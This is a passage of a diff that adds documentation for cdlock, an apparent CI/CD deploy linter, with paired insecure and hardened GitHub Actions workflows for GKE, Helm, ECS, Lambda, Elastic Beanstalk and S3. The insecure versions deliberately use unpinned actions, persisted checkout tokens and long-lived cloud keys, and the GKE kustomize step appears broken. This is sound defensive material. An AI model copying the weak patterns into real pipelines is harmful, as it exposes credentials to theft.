+          registry: ${{ env.GAR_LOCATION }}-docker.pkg.dev
+      - name: Set up GKE credentials
+        uses: google-github-actions/get-gke-credentials@6051de21ad50fbb1767bc93c11357a49082ad116 # v2
+        with:
+          cluster_name: ${{ env.GKE_CLUSTER }}
+          location: ${{ env.GKE_ZONE }}
+      - name: Build and push Docker container
+        run: |-
+          DOCKER_TAG="${GAR_LOCATION}-docker.pkg.dev/${PROJECT_ID}/${REPOSITORY}/${IMAGE}:${GITHUB_SHA}"
+          docker build \
+            --tag "${DOCKER_TAG}" \
+            --build-arg GITHUB_SHA="${GITHUB_SHA}" \
+            --build-arg GITHUB_REF="${GITHUB_REF}" \
+            .
+          docker push "${DOCKER_TAG}"
+      - name: Set up Kustomize
+        run: |-
+          curl -sfLo kustomize https://github.com/kubernetes-sigs/kustomize/releases/download/kustomize%2Fv5.4.3/kustomize_v5.4.3_linux_amd64.tar.gz
+          chmod u+x ./kustomize
+      - name: Deploy to GKE
+        run: |-
+          ./kustomize edit set image LOCATION-docker.pkg.dev/PROJECT_ID/REPOSITORY/IMAGE:TAG=$GAR_LOCATION-docker.pkg.dev/$PROJECT_ID/$REPOSITORY/$IMAGE:$GITHUB_SHA
+          ./kustomize build . | kubectl apply -f -
+          kubectl rollout status deployment/$DEPLOYMENT_NAME
+          kubectl get services -o wide
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/gke/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: Build and Deploy to GKE
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: auth
+        uses: google-github-actions/auth@7c6bc770dae815cd3e89ee6cdf493a5fab2cc093
+        with:
+          workload_identity_provider: projects/123456789/locations/global/workloadIdentityPools/my-pool/providers/my-provider
+          service_account: gke-deployer@my-project.iam.gserviceaccount.com
+      - id: kubeconfig
+        name: kubeconfig with a short-lived access token (no gke-gcloud-auth-plugin needed)
+        uses: google-github-actions/get-gke-credentials@3da1e46a907576cefaa90c484278bb5b259dd395
+        with:
+          cluster_name: cluster-1
+          location: us-central1-c
+      - id: deploy
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: |
+          kubectl set image deployment/gke-test static-site="us-central1-docker.pkg.dev/my-project/samples/static-site@$DIGEST"
+          kubectl rollout status deployment/gke-test --timeout=5m
+```
+
+## Walkthrough transcript
+
+GKE. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks four lines, each where the problem is: a deploy job that builds code, a deploy job that checks out the repository, and a checkout that leaves the token on disk.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/gke
+
+
+---
+title: "cdlock example: Helm"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Helm
+
+Today's workflow: Helm with values set at deploy time: the rendered release never existed as
+
+`cdlock check -profile github` gives it 6 refusals:
+
+- line 17, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 17, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 17, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 19, `uses-unpinned`: azure/setup-helm@v4 is not pinned to a full commit SHA; tags and branches move
+- line 21, `uses-unpinned`: azure/k8s-set-context@v4 is not pinned to a full commit SHA; tags and branches move
+- line 26, `run-interpolation`: ${{ }} in run: is expanded before the shell parses it; pass the value through env: and read "$NAME"
+
+## The workflow today
+
+```yaml
+# Helm with values set at deploy time: the rendered release never existed as
+# an artifact anyone reviewed or signed.
+name: deploy web with helm
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: helm
+        uses: azure/setup-helm@v4
+      - id: kube
+        uses: azure/k8s-set-context@v4
+        with:
+          method: kubeconfig
+          kubeconfig: ${{ secrets.KUBECONFIG }}
+      - id: upgrade
+        run: |
+          helm upgrade --install web charts/web \
+            --set image.tag=${{ github.sha }} -f charts/web/values-prod.yaml
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/helm/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy web with helm
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/deploy-web-production
+          role-duration-seconds: "900"
+          aws-region: us-east-1
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/deploy-web-production
+          environment: production
+      - id: upgrade
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: |
+          aws eks update-kubeconfig --name prod
+          helm upgrade --install web oci://123456789012.dkr.ecr.us-east-1.amazonaws.com/charts/web --version 1.4.0 \
+            --set image.digest="$DIGEST" --atomic --wait
+```
+
+## Walkthrough transcript
+
+Helm. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks six lines, each where the problem is: actions pinned by tag, workflow input pasted into a shell command, and a deploy job that checks out the repository.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Helm installs into a namespace cdlock's admission webhook enforces. The signed image installs. An upgrade to an unsigned image is denied.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/helm
+
+
+---
+title: "cdlock example: Amazon ECS"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Amazon ECS
+
+Today's workflow: The AWS-documented ECS pipeline: long-lived keys in secrets, actions by tag.
+
+`cdlock check -profile github` gives it 11 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 11, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 11, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 11, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 13, `static-cloud-key`: with.aws-access-key-id passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- line 13, `static-cloud-key`: with.aws-secret-access-key passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- line 13, `uses-unpinned`: aws-actions/configure-aws-credentials@v4 is not pinned to a full commit SHA; tags and branches move
+- line 19, `uses-unpinned`: aws-actions/amazon-ecr-login@v2 is not pinned to a full commit SHA; tags and branches move
+- line 21, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+- line 27, `uses-unpinned`: aws-actions/amazon-ecs-render-task-definition@v1 is not pinned to a full commit SHA; tags and branches move
+- line 33, `uses-unpinned`: aws-actions/amazon-ecs-deploy-task-definition@v2 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# The AWS-documented ECS pipeline: long-lived keys in secrets, actions by tag.
+name: deploy api to ecs
+on:
+  push:
+    branches: [main]
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          aws-access-key-id: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          aws-secret-access-key: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          aws-region: us-east-1
+      - id: login
+        uses: aws-actions/amazon-ecr-login@v2
+      - id: build
+        env:
+          REGISTRY: ${{ steps.login.outputs.registry }}
+        run: |
+          docker build -t "$REGISTRY/api:$GITHUB_SHA" .
+          docker push "$REGISTRY/api:$GITHUB_SHA"
+      - id: render
+        uses: aws-actions/amazon-ecs-render-task-definition@v1
+        with:
+          task-definition: task-definition.json
+          container-name: api
+          image: 123456789012.dkr.ecr.us-east-1.amazonaws.com/api:latest
+      - id: deploy
+        uses: aws-actions/amazon-ecs-deploy-task-definition@v2
+        with:
+          task-definition: ${{ steps.render.outputs.task-definition }}
+          service: api
+          cluster: prod-cluster
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/aws-ecs/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy api to ecs
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/deploy-api-production
+          role-duration-seconds: "900"
+          aws-region: us-east-1
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/deploy-api-production
+          environment: production
+      - id: deploy
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: |
+          aws ecs describe-task-definition --task-definition api --query taskDefinition > current.json
+          jq --arg img "123456789012.dkr.ecr.us-east-1.amazonaws.com/api@$DIGEST" '.containerDefinitions[0].image = $img
+            | {family, containerDefinitions, executionRoleArn, taskRoleArn, networkMode, requiresCompatibilities, cpu, memory}' current.json > next.json
+          arn=$(aws ecs register-task-definition --cli-input-json file://next.json --query taskDefinition.taskDefinitionArn --output text)
+          aws ecs update-service --cluster prod-cluster --service api --task-definition "$arn"
+```
+
+## Walkthrough transcript
+
+Amazon ECS. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks ten lines, each where the problem is: actions pinned by tag, a long-lived cloud key, and a deploy job that builds code.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused. Then it checks the deploy role. Trusting only production, it passes; loosened to any branch, it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/aws-ecs
+
+
+---
+title: "cdlock example: AWS Lambda"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to AWS Lambda
+
+`cdlock check -profile github` gives it 7 refusals:
+
+- line 15, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 15, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 15, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 17, `cache-in-deploy-file`: caches in a deploy file let a lower-trust run plant code a release restores (Ultralytics, mistralai)
+- line 17, `uses-unpinned`: actions/setup-python@v5 is not pinned to a full commit SHA; tags and branches move
+- line 22, `uses-unpinned`: aws-actions/configure-aws-credentials@v4 is not pinned to a full commit SHA; tags and branches move
+- line 27, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+
+## The workflow today
+
+```yaml
+name: deploy function to lambda
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: python
+        uses: actions/setup-python@v5
+        with:
+          python-version: "3.13"
+          cache: pip
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/deploy
+          aws-region: us-east-1
+      - id: deploy
+        run: |
+          pip install -r requirements.txt -t build/
+          cp -r src/* build/ && cd build && zip -r ../function.zip .
+          aws lambda update-function-code --function-name orders-handler --zip-file fileb://../function.zip
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/aws-lambda/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy function to lambda
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/deploy-orders-production
+          role-duration-seconds: "900"
+          aws-region: us-east-1
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/deploy-orders-production
+          environment: production
+      - id: deploy
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: aws lambda update-function-code --function-name orders-handler --image-uri "123456789012.dkr.ecr.us-east-1.amazonaws.com/orders@$DIGEST"
+```
+
+## Walkthrough transcript
+
+AWS Lambda. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks seven lines, each where the problem is: actions pinned by tag, a deploy job that builds code, and a build cache inside the deploy.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused. Then it checks the deploy role. Trusting only production, it passes; loosened to any branch, it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/aws-lambda
+
+
+---
+title: "cdlock example: Elastic Beanstalk"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Elastic Beanstalk
+
+Today's workflow: The einaregilsson/beanstalk-deploy README (AWS publishes no Beanstalk action): long-lived keys in repository secrets, zip and deploy in one job, actions by tag.
+
+`cdlock check -profile github` gives it 10 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 8, `deploy-no-environment`: job build deploys (einaregilsson/beanstalk-deploy@v22) but declares no environment:, so no required reviewer gates it, a cloud's OIDC trust cannot pin an environment, and any secret it reads is a repository secret any branch can read; give it environment: with required reviewers
+- line 11, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 11, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 11, `uses-unpinned`: actions/checkout@v6 is not pinned to a full commit SHA; tags and branches move
+- line 15, `secrets-reference`: secrets.AWS_ACCESS_KEY_ID: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+- line 15, `secrets-reference`: secrets.AWS_SECRET_ACCESS_KEY: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+- line 15, `static-cloud-key`: with.aws_access_key passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- line 15, `static-cloud-key`: with.aws_secret_key passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- line 15, `uses-unpinned`: einaregilsson/beanstalk-deploy@v22 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# The einaregilsson/beanstalk-deploy README (AWS publishes no Beanstalk action): long-lived keys in repository secrets, zip and deploy in one job, actions by tag.
+name: Deploy master
+on:
+  push:
+    branches:
+      - main
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout source code
+        uses: actions/checkout@v6
+      - name: Generate deployment package
+        run: zip -r deploy.zip . -x '*.git*'
+      - name: Deploy to EB
+        uses: einaregilsson/beanstalk-deploy@v22
+        with:
+          aws_access_key: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          aws_secret_key: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          application_name: MyApplicationName
+          environment_name: MyApplication-Environment
+          version_label: 12345
+          region: us-west-2
+          deployment_package: deploy.zip
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/elastic-beanstalk/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: Deploy master
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            deploy.zip
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+      - id: upload
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
+        with:
+          name: bundle
+          path: deploy.zip
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: fetch
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333
+        with:
+          name: bundle
+      - id: same-bytes
+        name: the file deployed is the file verify proved
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: echo "${DIGEST#sha256:}  deploy.zip" | sha256sum -c -
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/eb-deploy-production
+          role-duration-seconds: "900"
+          aws-region: us-west-2
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/eb-deploy-production
+          environment: production
+      - id: deploy
+        name: the application version is named by the verified digest
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: |
+          label="${DIGEST#sha256:}"
+          aws s3 cp deploy.zip "s3://example-eb-bundles/MyApplicationName/$label.zip"
+          aws elasticbeanstalk create-application-version --application-name MyApplicationName \
+            --version-label "$label" --source-bundle "S3Bucket=example-eb-bundles,S3Key=MyApplicationName/$label.zip"
+          aws elasticbeanstalk update-environment --environment-name MyApplication-Environment --version-label "$label"
+```
+
+## Walkthrough transcript
+
+Elastic Beanstalk. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks ten lines, each where the problem is: actions pinned by tag, a long-lived cloud key, and a secret readable outside the deploy job.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies deploy.zip against the production policy. It passes. Add one byte to deploy.zip, and it is refused. Then it checks the deploy role. Trusting only production, it passes; loosened to any branch, it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/elastic-beanstalk
+
+
+---
+title: "cdlock example: Amazon S3"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Amazon S3
+
+`cdlock check -profile github` gives it 8 refusals:
+
+- line 5, `permissions-broad`: permission *:write-all is broader than the whole workflow; grant write scopes on the job that needs them
+- line 11, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 11, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 11, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 13, `cache-in-deploy-file`: caches in a deploy file let a lower-trust run plant code a release restores (Ultralytics, mistralai)
+- line 13, `uses-unpinned`: actions/setup-node@v4 is not pinned to a full commit SHA; tags and branches move
+- line 18, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+- line 20, `uses-unpinned`: aws-actions/configure-aws-credentials@v4 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+name: deploy docs site to s3
+on:
+  push:
+    branches: [main]
+permissions: write-all
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: docs
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: node
+        uses: actions/setup-node@v4
+        with:
+          node-version: "22"
+          cache: npm
+      - id: build
+        run: npm ci && npm run build
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/docs-deploy
+          aws-region: us-east-1
+      - id: sync
+        run: aws s3 sync dist/ s3://docs.example.com
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/aws-s3-static-site/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy docs site to s3
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            site.tar
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+      - id: upload
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
+        with:
+          name: site
+          path: site.tar
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-docs
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: fetch
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333
+        with:
+          name: site
+      - id: same-bytes
+        name: the file deployed is the file verify proved
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: echo "${DIGEST#sha256:}  site.tar" | sha256sum -c -
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/docs-deploy-production
+          role-duration-seconds: "900"
+          aws-region: us-east-1
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/docs-deploy-production
+          environment: production
+      - id: sync
+        run: |
+          mkdir dist && tar -xf site.tar -C dist
+          aws s3 sync dist/ s3://docs.example.com --delete
+```
+
+## Walkthrough transcript
+
+Amazon S3. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks eight lines, each where the problem is: actions pinned by tag, a deploy job that builds code, and a build cache inside the deploy.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies site.tar against the production policy. It passes. Add one byte to site.tar, and it is refused. Then it checks the deploy role. Trusting only production, it passes; loosened to any branch, it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/aws-s3-static-site
+
+
+---
+title: "cdlock example: Cloud Run"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Cloud Run
+
+`cdlock check -profile github` gives it 5 refusals:
+
+- line 15, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
